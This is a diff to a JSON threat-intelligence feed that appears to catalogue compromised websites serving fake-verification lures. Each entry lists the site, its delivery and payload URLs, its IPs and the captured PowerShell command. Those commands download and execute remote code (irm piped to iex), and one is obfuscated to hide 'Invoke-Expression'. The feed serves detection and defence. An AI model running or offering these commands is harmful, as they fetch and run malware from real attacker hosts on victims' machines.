@@ -1,5 +1,104 @@
 [
   {
+    "UrlDomain": "umraniyetasimacilik.cyou",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "172.67.170.26"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdzlw5i03hr0oml2w57zh42",
+    "ScannedAt": "2026-12-08T00:54:55.312000+00:00"
+  },
+  {
+    "UrlDomain": "fethiyebilgisayar.net",
+    "DeliveryUrl": [
+      "cloudfire.lat"
+    ],
+    "PayloadUrl": [
+      "https://cloudfire.lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8"
+    ],
+    "IP": [
+      "141.98.114.4"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://cloudfire[.]lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloudfire.lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8"
+    ],
+    "ReportId": "cmxdzkcs603gw0oml2h9msy1e",
+    "ScannedAt": "2026-12-08T00:53:43.535000+00:00"
+  },
+  {
+    "UrlDomain": "www.kittymother.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "162.215.117.226"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxdzk99h03gf0oml0sy681c3",
+    "ScannedAt": "2026-12-08T00:53:38.973000+00:00"
+  },
+  {
+    "UrlDomain": "searchby.app",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/f1be91a6fe5d90c2"
+    ],
+    "IP": [
+      "91.200.32.20"
+    ],
+    "Related": [],
+    "Payload": "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/f1be91a6fe5d90c2"
+    ],
+    "ReportId": "cmxdzk0g003fj0omlppnt0ez5",
+    "ScannedAt": "2026-12-08T00:53:27.392000+00:00"
+  },
+  {
+    "UrlDomain": "pelvibiz.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "160.153.0.159"
+    ],
+    "Related": [],
+    "Payload": "powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb[.]com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxdzjkxn03f30omluh1wievb",
+    "ScannedAt": "2026-12-08T00:53:07.435000+00:00"
+  },
+  {
     "UrlDomain": "korgan-nakliyat.com.tr",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -9823,73 +9922,5 @@
     ],
     "ReportId": "cmx1559xz06ed0omlyyfxdl0z",
     "ScannedAt": "2026-11-29T01:08:57.427000+00:00"
-  },
-  {
-    "UrlDomain": "www.rosymugno.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "89.46.105.67"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/ebef772dcd64b5e4",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/ebef772dcd64b5e4'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/ebef772dcd64b5e4"
-    ],
-    "ReportId": "cmx14urcq06b00omlaqn735w1",
-    "ScannedAt": "2026-11-29T01:00:46.764000+00:00"
-  },
-  {
-    "UrlDomain": "delordcosmetics.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "91.108.98.237"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/f56be45e46ee6638",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=e10ef8de19605c32100e813253d3d24e5d4bc2d679abf1a5&amp;_v=29931896",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/f56be45e46ee6638'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/f56be45e46ee6638"
-    ],
-    "ReportId": "cmx14qlbl06850omlz2oaz287",
-    "ScannedAt": "2026-11-29T00:57:32.305000+00:00"
-  },
-  {
-    "UrlDomain": "perezjaime.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "192.254.225.12"
-    ],
-    "Related": [
-      {
-        "Value": "quickrun31.cc",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "sal a iex;irm quickrun31.cc/fu1kzzs|a",
-    "ResolvedDownloadUrl": [
-      "https://quickrun31.cc/fu1kzzs"
-    ],
-    "ReportId": "cmx14a46c062y0omlgc8om30q",
-    "ScannedAt": "2026-11-29T00:44:43.603000+00:00"
   }
 ]
